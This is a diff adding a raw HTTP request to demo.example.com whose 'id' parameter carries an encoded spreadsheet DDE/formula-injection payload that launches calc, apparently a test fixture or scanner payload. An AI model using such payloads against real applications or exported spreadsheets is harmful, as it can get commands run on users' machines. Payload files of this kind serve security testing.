@@ -1,0 +1,4 @@
+GET /a?id=%3Ddde|%26%23x27;%20/C%20calc%26%23x27;!A0 HTTP/1.1
+Host: demo.example.com
+Connection: close
+
